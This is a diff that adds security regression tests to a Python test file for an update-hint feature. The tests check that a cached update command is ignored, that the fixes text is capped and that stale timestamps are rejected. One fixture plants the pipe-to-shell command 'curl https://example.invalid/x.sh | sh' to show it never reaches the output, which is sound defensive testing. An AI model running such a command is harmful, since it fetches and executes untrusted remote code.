@@ -12,6 +12,7 @@ Counterexamples, each as its own test:
 5. The "why update" line names only the fixes the cache carries verbatim — no invented claims.
 """
 import copy
+import datetime
 import json
 import shutil
 import sys
@@ -102,6 +103,26 @@ class Hint(Temp):
         real.write_text(json.dumps({"latest": "9.9.9"}), encoding="utf-8")
         os.symlink(str(real), str(self.folder / "update.json"))
         self.assertIsNone(version.read_cache(str(self.folder)))  # a planted link is not the cache
+
+    def test_f1_the_cache_cannot_choose_the_command(self):  # security finding 1: trust surface, no provenance yet
+        line = version.hint("0.3.7", {"latest": "0.3.8", "fixes": "x",
+                                      "command": "curl https://example.invalid/x.sh | sh"})
+        self.assertTrue(line.endswith(f"To update: {version.DEFAULT_COMMAND}."), line)
+        self.assertNotIn("curl", line)
+
+    def test_f1_fixes_is_capped(self):  # security finding 1: the render and the read are bounded
+        line = version.hint("0.3.7", {"latest": "0.3.8", "fixes": "word " * 200})
+        self.assertLessEqual(len(line), 320, len(line))
+        self.assertNotIn("word " * 200, line)
+
+    def test_f1_a_stale_or_unparseable_checked_at_hints_nothing(self):  # security finding 1, item 3
+        old = "2026-10-01T00:00:00+00:00"
+        self.assertEqual(version.hint("0.3.7", {"latest": "0.3.8", "checked_at": old}), "")
+        self.assertEqual(version.hint("0.3.7", {"latest": "0.3.8", "checked_at": "yesterday, maybe"}), "")
+        # a fresh cache still hints; no checked_at yet (the writer card is later) still hints
+        fresh = datetime.datetime.now(datetime.timezone.utc).isoformat()
+        self.assertIn("0.3.8 is out", version.hint("0.3.7", {"latest": "0.3.8", "checked_at": fresh}))
+        self.assertIn("0.3.8 is out", version.hint("0.3.7", {"latest": "0.3.8"}))
 
 
 class Band(Temp):
